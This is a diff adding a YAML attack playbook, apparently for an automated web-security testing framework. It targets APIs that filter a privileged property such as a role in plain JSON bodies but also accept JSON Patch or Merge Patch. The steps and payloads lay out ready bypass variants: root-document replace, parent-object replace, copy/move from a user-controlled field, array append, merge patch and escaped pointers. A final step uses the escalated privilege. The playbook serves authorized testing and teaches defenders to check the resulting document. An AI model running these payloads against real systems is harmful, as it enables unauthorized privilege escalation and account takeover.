@@ -1,0 +1,147 @@
+schema_version: "1.1.0"
+id: json-patch-field-filter-bypass
+title: "JSON Patch past a property filter: root replace, copy/move, parent objects"
+summary: >
+  An endpoint that blocks a privileged property (role, plan, owner) in a plain JSON body
+  may also accept JSON Patch (RFC 6902) or JSON Merge Patch (RFC 7396). Filters written for
+  patches usually inspect each operation's path for the forbidden name, which misses
+  operations that change it without naming it: a replace of the whole document (path ""),
+  a replace of a parent object, copy/move from a field you control, or array appends. The
+  reliable defense compares the resulting document, so read the result back after each try.
+category: web-appsec
+tags: [json-patch, merge-patch, mass-assignment, bopla, parser-differential, authz]
+
+target:
+  kind: api
+  base_url_var: TARGET_URL
+
+surface:
+  description: >
+    Applies to an endpoint that updates the caller's own object, refuses or drops a
+    privileged property sent as plain JSON, and also accepts application/json-patch+json
+    or application/merge-patch+json.
+  required_signals:
+    - web.input.patch_document
+    - access_control.property_level.privileged_field_filtered
+
+variables:
+  - name: TARGET_URL
+    type: uri
+    external: true
+  - name: session_token
+    type: token
+    external: true
+  - name: write_endpoint
+    type: string
+    description: Method + path that accepts patches (e.g. PATCH /api/me).
+  - name: priv_field
+    type: string
+    description: The privileged property as a JSON Pointer path (e.g. /role or /settings/role).
+  - name: priv_value
+    type: string
+    description: The privileged value (e.g. "admin").
+  - name: current_doc
+    type: dictionary
+    description: The object as GET returns it now.
+
+workflow_start: map-write-surface
+steps:
+  - id: map-write-surface
+    intent: >
+      Find update endpoints and the media types they take: API docs, an Accept-Patch
+      header, OPTIONS, a 415 listing supported types, or simply sending a one-operation
+      patch that changes a harmless field. Read the object (GET) to learn its shape and
+      where the privileged property lives.
+    impact: read_only
+    consumes: [TARGET_URL, session_token]
+    payloads:
+      - "GET {{TARGET_URL}}/api   (docs: look for json-patch+json / merge-patch+json)"
+      - "PATCH {{write_endpoint}}  Content-Type: application/json-patch+json  [{\"op\":\"replace\",\"path\":\"/displayName\",\"value\":\"probe\"}]"
+    captures:
+      - name: write_endpoint
+        from: derived
+      - name: current_doc
+        from: response.body
+      - name: priv_field
+        from: derived
+    pivots:
+      on_completion: [baseline-filter]
+
+  - id: baseline-filter
+    intent: >
+      Establish both controls and read the object back after each: the privileged field in
+      a plain JSON body, and a patch operation that names it directly. Both should be
+      refused (or silently dropped) for the filter to be worth bypassing.
+    impact: state_changing
+    consumes: [write_endpoint, priv_field, priv_value]
+    payloads:
+      - "PATCH {{write_endpoint}}  application/json  {\"role\":\"{{priv_value}}\"}   expect: 403/422 or dropped"
+      - "PATCH {{write_endpoint}}  application/json-patch+json  [{\"op\":\"replace\",\"path\":\"{{priv_field}}\",\"value\":\"{{priv_value}}\"}]   expect: refused"
+    success_indicators:
+      - kind: http
+        status: 403
+        match: "privileged field refused or unchanged on read-back"
+        confidence: high
+    pivots:
+      on_success: [patch-variants]
+      on_failure: [done-negative]
+
+  - id: patch-variants
+    intent: >
+      Change the privileged field without naming it in an operation's path. Try each,
+      reading the object back after every request; stop at the first that changes it.
+    impact: state_changing
+    consumes: [write_endpoint, priv_field, priv_value, current_doc]
+    payloads:
+      - "Root replace:   [{\"op\":\"replace\",\"path\":\"\",\"value\":{{current_doc}} with role set to {{priv_value}}}]   (also op add with path \"\")"
+      - "Parent replace: [{\"op\":\"replace\",\"path\":\"/settings\",\"value\":{\"role\":\"{{priv_value}}\",...}}]   when the field is nested"
+      - "Copy/move:      [{\"op\":\"replace\",\"path\":\"/displayName\",\"value\":\"{{priv_value}}\"},{\"op\":\"copy\",\"from\":\"/displayName\",\"path\":\"{{priv_field}}\"}]   (beats filters that check op values or only replace/add)"
+      - "Array append:   [{\"op\":\"add\",\"path\":\"/roles/-\",\"value\":\"{{priv_value}}\"}]   when privileges are a list"
+      - "Merge Patch:    application/merge-patch+json  {\"settings\":{\"role\":\"{{priv_value}}\"}}   (filters that check only top-level keys)"
+      - "Escaped pointer, if the filter compares raw strings: a path with ~0/~1 that unescapes to the field's parent"
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "GET of the object shows priv_field = priv_value"
+        confidence: high
+        note: >
+          A 200 on the PATCH proves nothing: some implementations drop the change after
+          applying the patch. Only the read-back counts.
+    pivots:
+      on_success: [confirm-privilege]
+      on_failure: [done-negative]
+
+  - id: confirm-privilege
+    intent: >
+      Use the privilege: call an endpoint or perform an action that the old value was
+      refused, and record both responses.
+    impact: state_changing
+    consumes: [priv_field]
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "a privileged route that returned 403 before now succeeds"
+        confidence: high
+    pivots:
+      on_success: [done-positive]
+      on_failure: [done-negative]
+
+  - id: done-positive
+    intent: Terminal - the patch format changed a property the filter protects.
+    impact: read_only
+
+  - id: done-negative
+    intent: >
+      Terminal - the filter checks the resulting document (or the privileged field is not
+      writable through any patch shape). Reach it only after every variant was read back.
+    impact: read_only
+
+verified_against:
+  provenance: lab_verified
+  target_lab: labs/reference/json-patch-field-filter-bypass.lab.mjs
+  date: "2026-12-06"
+
+references:
+  - "RFC 6902 (JSON Patch), RFC 6901 (JSON Pointer: the root is the empty string), RFC 7396 (JSON Merge Patch)"
+  - "OWASP API Security Top 10 2023: API3 Broken Object Property Level Authorization"
+  - "CWE-915 (Improperly Controlled Modification of Dynamically-Determined Object Attributes)"
